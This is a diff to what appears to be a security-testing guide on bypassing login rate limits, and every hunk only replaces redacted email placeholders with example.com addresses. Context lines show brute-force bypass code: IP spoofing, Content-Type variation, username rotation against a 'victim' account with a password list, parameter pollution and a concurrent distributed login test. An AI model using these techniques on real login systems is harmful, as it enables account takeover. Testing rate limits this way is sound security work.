@@ -112,7 +112,7 @@ def test_ip_spoofing_bypass(endpoint, method="POST", body=None):
 
     return bypasses_found
 
-login_body = {"username": "<EMAIL-REDACTED>", "password": "wrongpassword"}
+login_body = {"username": "test@example.com", "password": "wrongpassword"}
 bypasses = test_ip_spoofing_bypass("/auth/login", "POST", login_body)
 ```
 
@@ -207,7 +207,7 @@ def test_method_bypass(endpoint, original_body):
         if resp.status_code != 429:
             print(f"[BYPASS] Content-Type {ct}: {resp.status_code}")
 
-test_method_bypass("/auth/login", {"username": "<EMAIL-REDACTED>", "password": "wrong"})
+test_method_bypass("/auth/login", {"username": "test@example.com", "password": "wrong"})
 ```
 
 ### Step 5: Account-Level Bypass Techniques
@@ -219,7 +219,7 @@ import random
 
 def test_account_rotation_bypass(login_endpoint, target_password_list):
     """Test if rate limit is per-account, bypassed by rotating usernames."""
-    target_email = "<EMAIL-REDACTED>"
+    target_email = "victim@example.com"
 
     # Test 1: Per-account rate limit bypass by rotating the username field
     # with slight variations
@@ -229,7 +229,7 @@ def test_account_rotation_bypass(login_endpoint, target_password_list):
         f" {target_email}",
         f"{target_email} ",
         target_email.replace("@", "%40"),
-        f"+tag@".join(target_email.split("@")),  # <EMAIL-REDACTED>
+        f"+tag@".join(target_email.split("@")),  # victim+tag@example.com
     ]
 
     for password in target_password_list[:50]:
@@ -254,7 +254,7 @@ def test_parameter_pollution_bypass(endpoint):
         resp = requests.post(
             f"{BASE_URL}{endpoint}?{random_param}={i}",
             headers=headers,
-            json={"username": "<EMAIL-REDACTED>", "password": f"attempt_{i}"}
+            json={"username": "test@example.com", "password": f"attempt_{i}"}
         )
         if resp.status_code == 429:
             print(f"Parameter pollution failed at request {i+1}")
@@ -283,7 +283,7 @@ async def distributed_rate_limit_test(endpoint, total_requests=1000, concurrency
             async with session.post(
                 f"{BASE_URL}{endpoint}",
                 headers=req_headers,
-                json={"username": "<EMAIL-REDACTED>", "password": f"attempt_{request_num}"}
+                json={"username": "test@example.com", "password": f"attempt_{request_num}"}
             ) as resp:
                 if resp.status == 429:
                     results["rate_limited"] += 1
